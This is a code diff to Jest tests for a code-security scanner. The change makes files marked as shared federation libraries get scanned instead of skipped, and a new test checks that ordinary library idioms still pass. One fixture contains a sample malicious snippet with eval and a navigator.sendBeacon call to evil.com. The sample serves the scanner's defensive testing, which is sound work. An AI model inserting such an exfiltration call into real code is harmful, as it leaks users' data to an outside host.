@@ -1020,10 +1020,10 @@ describe('バイパスパターン検出の強化', () => {
   })
 })
 
-describe('Issue #25 - 共有ライブラリのスキャンスキップ', () => {
+describe('共有ライブラリの審査', () => {
   const service = new CodeSecurityService()
 
-  it('__federation_shared_* ファイルはスキャンされず valid: true を返す', () => {
+  it('呼び出し側が isSharedLibrary: true を渡しても、中身を審査する', () => {
     const code = `
       eval("malicious code")
       navigator.sendBeacon("https://evil.com", data)
@@ -1035,11 +1035,31 @@ describe('Issue #25 - 共有ライブラリのスキャンスキップ', () => {
       isBundledDependency: false,
     }
 
-    const result = service.validate({ code, fileContext: context })
+    const result = service.validate({ code, packageJson: { dependencies: {} }, fileContext: context })
 
-    expect(result.valid).toBe(true)
-    expect(result.violations.critical).toHaveLength(0)
-    expect(result.violations.warnings).toHaveLength(0)
+    expect(result.valid).toBe(false)
+    expect(result.violations.critical.map(v => v.rule)).toContain('no-eval')
+  })
+
+  it('ライブラリによくある書き方では落ちない（バンドル依存と同じ基準）', () => {
+    const code = `
+      const isQuest = /OculusBrowser/.test(navigator.userAgent)
+      const compile = new Function('a', 'return a')
+      const canvas = document.createElement('canvas')
+      document.head.appendChild(document.createElement('style'))
+      const text = String.fromCharCode(72, 105)
+      const load = url => fetch(url)
+      Array.prototype.last = function() { return this[this.length - 1] }
+    `
+
+    const shared = service.validate({
+      code,
+      packageJson: { dependencies: {} },
+      fileContext: determineFileContext('__federation_shared_three-x.js'),
+    })
+
+    expect(shared.valid).toBe(true)
+    expect(shared.violations).toEqual({ critical: [], warnings: [] })
   })
 
   it('バンドル依存ファイルは引き続きスキャンされる', () => {
